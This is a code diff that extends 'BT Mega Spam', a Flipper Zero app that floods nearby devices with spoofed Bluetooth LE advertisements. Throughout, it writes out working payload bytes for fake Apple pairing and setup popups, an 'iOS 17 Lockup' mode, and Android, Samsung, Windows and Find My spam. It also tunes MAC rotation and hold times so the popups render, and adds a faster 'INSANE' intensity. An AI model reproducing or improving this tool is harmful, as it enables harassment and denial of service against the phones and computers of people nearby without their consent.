@@ -1,9 +1,12 @@
-/* BT Mega Spam - 20-mode BLE spammer for Flipper Zero. Single-file build.
- * Uses the official furi_hal_bt_extra_beacon API.
- * Payload layouts: ECTO-1A (AppleJuice), Willy-JL / Spooks4576 (Xtreme ble_spam),
- * simondankelmann (Bluetooth-LE-Spam), dwgx (MAC rotation idea).
- * Apple modes keep a stable MAC (iOS needs repeats to render the card),
- * Android/Samsung/Windows modes rotate the MAC every packet.
+/* BT Mega Spam - BLE spammer for Flipper Zero. Single-file build.
+ * Official furi_hal_bt_extra_beacon API.
+ * Payloads: ECTO-1A (AppleJuice), Willy-JL / Spooks4576 (Xtreme ble_spam),
+ * simondankelmann (Bluetooth-LE-Spam), dwgx (MAC cycling idea).
+ *
+ * Apple popups need an UNCHANGED packet repeated for ~0.7s under one MAC,
+ * then a hard swap of MAC + bytes. Changing bytes every packet makes iOS
+ * rebuild the card from scratch and show nothing. Non-Apple protocols want
+ * a fresh MAC every packet. Address is a valid static random (top bits set).
  */
 
 #include <furi.h>
@@ -22,8 +25,10 @@
 
 #define TAG "BtMegaSpam"
 #define SPAM_MAX_PACKET 31
-#define SPAM_MODE_COUNT 20
-#define INTENSITY_COUNT 4
+#define SPAM_MODE_COUNT 33
+#define INTENSITY_COUNT 5
+#define PAIR_HOLD_MS 700
+#define NEARBY_HOLD_MS 900
 
 typedef enum {
     ModeKindPair,
@@ -40,31 +45,43 @@ typedef struct {
     const char* name;
     ModeKind kind;
     uint8_t param;
-    uint8_t tag; /* nearby action auth tag byte 0 */
+    uint8_t prefix;
 } SpamMode;
 
-/* param: model id for pair, action id for nearby, role for easysetup */
 static const SpamMode modes[SPAM_MODE_COUNT] = {
-    {"ALL / SINK",       ModeKindSink,      0x00, 0x00},
-    {"AirPods Pro",      ModeKindPair,      0x0E, 0x00},
-    {"AirPods 3",        ModeKindPair,      0x13, 0x00},
-    {"AirPods Pro 2",    ModeKindPair,      0x14, 0x00},
-    {"AirPods Max",      ModeKindPair,      0x0A, 0x00},
-    {"AirPods 2",        ModeKindPair,      0x0F, 0x00},
-    {"Beats Solo Pro",   ModeKindPair,      0x0C, 0x00},
-    {"Beats Buds",       ModeKindPair,      0x11, 0x00},
-    {"New iPhone",       ModeKindNearby,    0x09, 0x60},
-    {"Apple TV",         ModeKindNearby,    0x27, 0x60},
-    {"Apple TV Setup",   ModeKindNearby,    0x01, 0x60},
-    {"HomePod Setup",    ModeKindNearby,    0x0B, 0x60},
-    {"Apple Watch",      ModeKindNearby,    0x0D, 0x60},
-    {"iOS 17 Lockup",    ModeKindPair,      0x02, 0x01},
-    {"Android FastPair", ModeKindFastPair,  0x00, 0x00},
-    {"Samsung Buds",     ModeKindEasySetup, 0x0E, 0x00},
-    {"Samsung Watch",    ModeKindEasySetup, 0x0F, 0x00},
+    {"ALL / SINK",        ModeKindSink,      0x00, 0x00},
+    {"AirPods Pro",       ModeKindPair,      0x0E, 0x07},
+    {"AirPods Pro 2",     ModeKindPair,      0x14, 0x07},
+    {"AirPods 3",         ModeKindPair,      0x13, 0x07},
+    {"AirPods 2",         ModeKindPair,      0x0F, 0x07},
+    {"AirPods 1",         ModeKindPair,      0x02, 0x07},
+    {"AirPods Max",       ModeKindPair,      0x0A, 0x07},
+    {"Powerbeats Pro",    ModeKindPair,      0x0B, 0x07},
+    {"Powerbeats 3",      ModeKindPair,      0x03, 0x07},
+    {"Beats Solo Pro",    ModeKindPair,      0x0C, 0x07},
+    {"Beats Studio Buds", ModeKindPair,      0x11, 0x07},
+    {"Beats Fit Pro",     ModeKindPair,      0x12, 0x07},
+    {"Beats Flex",        ModeKindPair,      0x10, 0x07},
+    {"Beats X",           ModeKindPair,      0x05, 0x07},
+    {"Vision Pro",        ModeKindNearby,    0x0E, 0x00},
+    {"New iPhone",        ModeKindNearby,    0x09, 0x00},
+    {"Transfer Number",   ModeKindNearby,    0x02, 0x00},
+    {"Apple TV",          ModeKindNearby,    0x27, 0x00},
+    {"Apple TV Setup",    ModeKindNearby,    0x01, 0x00},
+    {"Apple TV Pair",     ModeKindNearby,    0x06, 0x00},
+    {"Apple TV New User", ModeKindNearby,    0x20, 0x00},
+    {"Apple TV AppleID",  ModeKindNearby,    0x2B, 0x00},
+    {"Apple TV Audio",    ModeKindNearby,    0x2F, 0x00},
+    {"Apple TV Color",    ModeKindNearby,    0x31, 0x00},
+    {"HomePod Setup",     ModeKindNearby,    0x0B, 0x00},
+    {"Apple Watch",       ModeKindNearby,    0x0D, 0x00},
+    {"iOS 17 Lockup",     ModeKindPair,      0x02, 0x01},
+    {"Android FastPair",  ModeKindFastPair,  0x00, 0x00},
+    {"Samsung Buds",      ModeKindEasySetup, 0x0E, 0x00},
+    {"Samsung Watch",     ModeKindEasySetup, 0x0F, 0x00},
     {"Windows SwiftPair", ModeKindSwiftPair, 0x00, 0x00},
-    {"Find My",          ModeKindFindMy,    0x10, 0x00},
-    {"Name Flood",       ModeKindNameFlood, 0x00, 0x00},
+    {"Find My",           ModeKindFindMy,    0x10, 0x00},
+    {"Name Flood",        ModeKindNameFlood, 0x00, 0x00},
 };
 
 static const char* flood_names[] = {
@@ -75,28 +92,27 @@ static const char* flood_names[] = {
 
 /* ---------- builders ---------- */
 
-/* Apple proximity pair. prefix 0x01/0x02 = lockup, 0x07/model = device popup */
 static uint8_t build_pair(uint8_t prefix, uint8_t model, uint8_t* out) {
     static const uint8_t base[31] = {
         0x1E, 0xFF, 0x4C, 0x00, 0x07, 0x19, 0x07, 0x0E, 0x20, 0x75, 0xAA,
         0x30, 0x01, 0x00, 0x00, 0x45, 0x12, 0x12, 0x12,
         0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
     };
+    static const uint8_t status[] = {0x55, 0x75, 0xAA};
     memcpy(out, base, sizeof(base));
     out[6] = prefix;
     out[7] = model;
+    out[9] = status[furi_hal_random_get() % COUNT_OF(status)];
     return sizeof(base);
 }
 
-/* Apple nearby action: 04 04 2a 00 00 00 block + 0f 05 c1 <action> <tag 3> */
-static uint8_t build_nearby(uint8_t action, uint8_t tag0, uint8_t* out) {
+static uint8_t build_nearby(uint8_t action, uint8_t* out) {
     static const uint8_t base[23] = {
         0x16, 0xFF, 0x4C, 0x00, 0x04, 0x04, 0x2A, 0x00, 0x00, 0x00, 0x0F,
         0x05, 0xC1, 0x09, 0x60, 0x4C, 0x95, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
     };
     memcpy(out, base, sizeof(base));
     out[13] = action;
-    out[14] = tag0;
     return sizeof(base);
 }
 
@@ -170,9 +186,9 @@ static uint8_t payload_build(uint8_t mode_index, uint8_t* out) {
 
     switch(m->kind) {
     case ModeKindPair:
-        return build_pair(m->tag ? m->tag : 0x07, m->param, out);
+        return build_pair(m->prefix ? m->prefix : 0x07, m->param, out);
     case ModeKindNearby:
-        return build_nearby(m->param, m->tag, out);
+        return build_nearby(m->param, out);
     case ModeKindFastPair:
         return build_fastpair(out);
     case ModeKindEasySetup:
@@ -191,10 +207,14 @@ static uint8_t payload_build(uint8_t mode_index, uint8_t* out) {
     }
 }
 
-/* Apple popups need a stable MAC, everyone else wants a fresh one per packet */
-static bool mode_needs_stable_mac(uint8_t mode_index) {
+static bool mode_is_apple(uint8_t mode_index) {
     ModeKind k = modes[mode_index].kind;
     return k == ModeKindPair || k == ModeKindNearby;
+}
+
+static uint16_t mode_hold_ms(uint8_t mode_index) {
+    if(modes[mode_index].kind == ModeKindNearby) return NEARBY_HOLD_MS;
+    return PAIR_HOLD_MS;
 }
 
 /* ---------- state ---------- */
@@ -212,6 +232,7 @@ typedef struct {
 
     volatile bool running;
     volatile bool exiting;
+    bool radio_ok;
     uint8_t mode;
     uint8_t intensity;
     uint8_t power;
@@ -220,9 +241,10 @@ typedef struct {
     uint8_t phase;
 } SpamApp;
 
-static const char* intensity_labels[INTENSITY_COUNT] = {"SOFT", "NORMAL", "HARD", "TURBO"};
-static const uint16_t intensity_ms[INTENSITY_COUNT] = {200, 100, 50, 20};
-static const uint8_t intensity_burst[INTENSITY_COUNT] = {1, 1, 1, 2};
+static const char* intensity_labels[INTENSITY_COUNT] = {
+    "SOFT", "NORMAL", "HARD", "TURBO", "INSANE"};
+static const uint16_t intensity_ms[INTENSITY_COUNT] = {250, 120, 60, 30, 20};
+static const uint8_t intensity_burst[INTENSITY_COUNT] = {1, 1, 1, 1, 2};
 
 static const struct {
     const char* label;
@@ -300,9 +322,13 @@ static void draw_callback(Canvas* canvas, void* ctx) {
     furi_mutex_acquire(app->mutex, FuriWaitForever);
 
     bool running = app->running;
+    bool radio_ok = app->radio_ok;
     uint8_t mode = app->mode;
     uint8_t intensity = app->intensity;
     uint8_t power = app->power;
+    uint8_t phase = app->phase;
+    uint32_t sent = app->sent;
+    uint32_t start_tick = app->start_tick;
 
     canvas_set_color(canvas, ColorWhite);
     canvas_draw_box(canvas, 0, 0, 128, 64);
@@ -315,7 +341,7 @@ static void draw_callback(Canvas* canvas, void* ctx) {
     draw_battery(canvas, furi_hal_power_get_pct());
     canvas_set_color(canvas, ColorBlack);
 
-    if(running) draw_waves(canvas, 16, 26, app->phase);
+    if(running) draw_waves(canvas, 16, 26, phase);
     draw_bt_rune(canvas, 16, 26);
     if(running) {
         canvas_draw_disc(canvas, 16, 26, 2);
@@ -333,17 +359,21 @@ static void draw_callback(Canvas* canvas, void* ctx) {
     canvas_draw_str_aligned(canvas, 126, 33, AlignRight, AlignBottom, idx);
 
     draw_bars(canvas, 34, 35, intensity);
-    draw_text_fit(canvas, 52, 33, intensity_labels[intensity], 40, FontSecondary);
+    draw_text_fit(canvas, 56, 33, intensity_labels[intensity], 36, FontSecondary);
 
     canvas_draw_line(canvas, 3, 38, 125, 38);
 
-    uint32_t pps = 0;
-    if(running && app->start_tick) {
-        uint32_t dt = (furi_get_tick() - app->start_tick) / 1000;
-        if(dt > 0) pps = app->sent / dt;
-    }
     char line[40];
-    snprintf(line, sizeof(line), "TX %s  %lup/s", powers[power].label, (unsigned long)pps);
+    if(!radio_ok) {
+        snprintf(line, sizeof(line), "BT OFF - enable in settings");
+    } else {
+        uint32_t pps = 0;
+        if(running && start_tick) {
+            uint32_t dt = (furi_get_tick() - start_tick) / 1000;
+            if(dt > 0) pps = sent / dt;
+        }
+        snprintf(line, sizeof(line), "TX %s  %lup/s", powers[power].label, (unsigned long)pps);
+    }
     draw_text_fit(canvas, 3, 47, line, 122, FontSecondary);
 
     elements_button_left(canvas, "mode");
@@ -353,56 +383,80 @@ static void draw_callback(Canvas* canvas, void* ctx) {
     furi_mutex_release(app->mutex);
 }
 
-/* ---------- worker ---------- */
+/* ---------- radio ---------- */
 
-static void send_packet(SpamApp* app, uint8_t* packet, uint16_t iv, uint8_t power, bool rotate_mac) {
-    GapExtraBeaconConfig cfg = app->base_config;
-    cfg.adv_power_level = powers[power].level;
-    cfg.min_adv_interval_ms = iv;
-    cfg.max_adv_interval_ms = iv + iv / 2;
-    if(rotate_mac) furi_hal_random_fill_buf(cfg.address, sizeof(cfg.address));
+static void make_random_address(uint8_t* addr) {
+    furi_hal_random_fill_buf(addr, 6);
+    addr[5] |= 0xC0; /* static random address: top two bits must be set */
+}
 
-    uint8_t len = payload_build(app->mode, packet);
-
-    if(!furi_hal_bt_extra_beacon_set_config(&cfg)) {
-        FURI_LOG_E(TAG, "set_config failed");
+static bool beacon_send(GapExtraBeaconConfig* cfg, const uint8_t* packet, uint8_t len) {
+    if(furi_hal_bt_extra_beacon_is_active()) {
+        furi_hal_bt_extra_beacon_stop();
     }
-    if(!furi_hal_bt_extra_beacon_set_data(packet, len)) {
-        FURI_LOG_E(TAG, "set_data failed");
+    if(!furi_hal_bt_extra_beacon_set_config(cfg)) {
+        furi_hal_bt_extra_beacon_stop();
+        furi_delay_ms(2);
+        if(!furi_hal_bt_extra_beacon_set_config(cfg)) return false;
     }
-    if(!furi_hal_bt_extra_beacon_start()) {
-        FURI_LOG_E(TAG, "start failed");
-    }
+    if(!furi_hal_bt_extra_beacon_set_data(packet, len)) return false;
+    return furi_hal_bt_extra_beacon_start();
 }
 
 static int32_t spam_thread(void* ctx) {
     SpamApp* app = ctx;
     uint8_t packet[SPAM_MAX_PACKET];
-    uint8_t mac_cycle = 0;
-    bool stable_mac = mode_needs_stable_mac(app->mode);
+    GapExtraBeaconConfig cfg = app->base_config;
+    uint8_t len = 0;
+    uint32_t rebuild_at = 0;
+    bool built = false;
+    uint32_t fails = 0;
 
     while(app->running) {
         uint8_t intensity = app->intensity;
         uint8_t burst = intensity_burst[intensity];
         uint16_t slice = intensity_ms[intensity] / burst;
+        if(slice < 10) slice = 10;
 
         for(uint8_t b = 0; b < burst; b++) {
             if(!app->running) break;
 
-            bool rotate = !stable_mac || (++mac_cycle >= 50);
-            if(mac_cycle >= 50) mac_cycle = 0;
-
             furi_mutex_acquire(app->mutex, FuriWaitForever);
-            send_packet(app, packet, slice, app->power, rotate);
-            app->sent++;
+            uint8_t mode = app->mode;
+            cfg.adv_power_level = powers[app->power].level;
+            cfg.min_adv_interval_ms = slice;
+            cfg.max_adv_interval_ms = slice + slice / 2;
             furi_mutex_release(app->mutex);
+
+            bool apple = mode_is_apple(mode);
+            uint32_t now = furi_get_tick();
+
+            /* Apple: hold one MAC + one packet, then hard-swap both.
+             * Everything else: brand new MAC and bytes on every packet. */
+            if(!built || !apple || now >= rebuild_at) {
+                make_random_address(cfg.address);
+                len = payload_build(mode, packet);
+                built = true;
+                rebuild_at = now + mode_hold_ms(mode);
+            }
+
+            if(beacon_send(&cfg, packet, len)) {
+                fails = 0;
+                furi_mutex_acquire(app->mutex, FuriWaitForever);
+                app->sent++;
+                furi_mutex_release(app->mutex);
+            } else {
+                fails++;
+                if(fails > 40) {
+                    furi_delay_ms(50);
+                    fails = 0;
+                    built = false;
+                }
+            }
 
             furi_thread_flags_wait(1, FuriFlagWaitAny, slice);
             furi_hal_bt_extra_beacon_stop();
         }
-
-        stable_mac = mode_needs_stable_mac(app->mode);
-        if(stable_mac) mac_cycle = 0;
     }
 
     return 0;
@@ -412,12 +466,20 @@ static int32_t spam_thread(void* ctx) {
 
 static void start_spam(SpamApp* app) {
     if(app->running) return;
+    if(!app->radio_ok) {
+        notification_message(app->notification, &sequence_error);
+        return;
+    }
+
     app->sent = 0;
     app->start_tick = furi_get_tick();
     app->running = true;
+
+    app->thread = furi_thread_alloc_ex("BtMegaSpam", 4096, spam_thread, app);
+    furi_thread_start(app->thread);
+
     notification_message(app->notification, &sequence_display_backlight_enforce_on);
     notification_message(app->notification, &sequence_blink_start_cyan);
-    furi_thread_start(app->thread);
 }
 
 static void stop_spam(SpamApp* app) {
@@ -425,6 +487,8 @@ static void stop_spam(SpamApp* app) {
     app->running = false;
     furi_thread_flags_set(furi_thread_get_id(app->thread), 1);
     furi_thread_join(app->thread);
+    furi_thread_free(app->thread);
+    app->thread = NULL;
     notification_message(app->notification, &sequence_blink_stop);
     notification_message(app->notification, &sequence_display_backlight_enforce_auto);
 }
@@ -438,6 +502,7 @@ static void restart_spam(SpamApp* app) {
 static void input_callback(InputEvent* event, void* ctx) {
     SpamApp* app = ctx;
     bool changed = true;
+    bool need_restart = false;
 
     furi_mutex_acquire(app->mutex, FuriWaitForever);
 
@@ -455,15 +520,19 @@ static void input_callback(InputEvent* event, void* ctx) {
             break;
         case InputKeyLeft:
             app->mode = (app->mode + SPAM_MODE_COUNT - 1) % SPAM_MODE_COUNT;
+            need_restart = true;
             break;
         case InputKeyRight:
             app->mode = (app->mode + 1) % SPAM_MODE_COUNT;
+            need_restart = true;
             break;
         case InputKeyUp:
             app->intensity = (app->intensity + 1) % INTENSITY_COUNT;
+            need_restart = true;
             break;
         case InputKeyDown:
             app->intensity = (app->intensity + INTENSITY_COUNT - 1) % INTENSITY_COUNT;
+            need_restart = true;
             break;
         case InputKeyBack:
             app->exiting = true;
@@ -478,8 +547,10 @@ static void input_callback(InputEvent* event, void* ctx) {
     case InputTypeLong:
         if(event->key == InputKeyUp) {
             app->power = (app->power + 1) % POWER_COUNT;
+            need_restart = true;
         } else if(event->key == InputKeyDown) {
             app->power = (app->power + POWER_COUNT - 1) % POWER_COUNT;
+            need_restart = true;
         } else {
             changed = false;
         }
@@ -488,8 +559,10 @@ static void input_callback(InputEvent* event, void* ctx) {
     case InputTypeRepeat:
         if(event->key == InputKeyLeft) {
             app->mode = (app->mode + SPAM_MODE_COUNT - 1) % SPAM_MODE_COUNT;
+            need_restart = true;
         } else if(event->key == InputKeyRight) {
             app->mode = (app->mode + 1) % SPAM_MODE_COUNT;
+            need_restart = true;
         } else {
             changed = false;
         }
@@ -500,10 +573,7 @@ static void input_callback(InputEvent* event, void* ctx) {
         break;
     }
 
-    bool need_restart = changed && app->running &&
-                        (event->key == InputKeyLeft || event->key == InputKeyRight ||
-                         event->key == InputKeyUp || event->key == InputKeyDown);
-
+    need_restart = need_restart && app->running;
     furi_mutex_release(app->mutex);
 
     if(need_restart) restart_spam(app);
@@ -527,28 +597,29 @@ int32_t bt_mega_spam_app(void* p) {
     uint8_t prev_data[EXTRA_BEACON_MAX_DATA_SIZE];
     uint8_t prev_len = furi_hal_bt_extra_beacon_get_data(prev_data);
     bool prev_active = furi_hal_bt_extra_beacon_is_active();
+    if(prev_active) furi_hal_bt_extra_beacon_stop();
 
     SpamApp* app = malloc(sizeof(SpamApp));
     memset(app, 0, sizeof(SpamApp));
     app->mutex = furi_mutex_alloc(FuriMutexTypeNormal);
 
     app->bt = furi_record_open(RECORD_BT);
-    bt_disconnect(app->bt);
     furi_hal_bt_ensure_c2_mode(BleGlueC2ModeStack);
+    app->radio_ok = furi_hal_bt_is_alive();
+    if(app->radio_ok) bt_disconnect(app->bt);
 
     app->base_config.adv_channel_map = GapAdvChannelMapAll;
     app->base_config.adv_power_level = GapAdvPowerLevel_6dBm;
     app->base_config.address_type = GapAddressTypeRandom;
-    app->base_config.min_adv_interval_ms = 100;
-    app->base_config.max_adv_interval_ms = 150;
-    furi_hal_random_fill_buf(app->base_config.address, 6);
+    app->base_config.min_adv_interval_ms = 120;
+    app->base_config.max_adv_interval_ms = 180;
+    make_random_address(app->base_config.address);
 
     app->power = 0;
-    app->intensity = 1;
+    app->intensity = 2;
     app->mode = 1;
 
     app->notification = furi_record_open(RECORD_NOTIFICATION);
-    app->thread = furi_thread_alloc_ex("BtMegaSpam", 3072, spam_thread, app);
 
     app->view_port = view_port_alloc();
     view_port_draw_callback_set(app->view_port, draw_callback, app);
@@ -573,8 +644,6 @@ int32_t bt_mega_spam_app(void* p) {
     view_port_free(app->view_port);
     furi_record_close(RECORD_GUI);
     furi_record_close(RECORD_NOTIFICATION);
-
-    furi_thread_free(app->thread);
 
     if(furi_hal_bt_extra_beacon_is_active()) furi_hal_bt_extra_beacon_stop();
     if(prev_ptr) furi_hal_bt_extra_beacon_set_config(&prev_cfg);
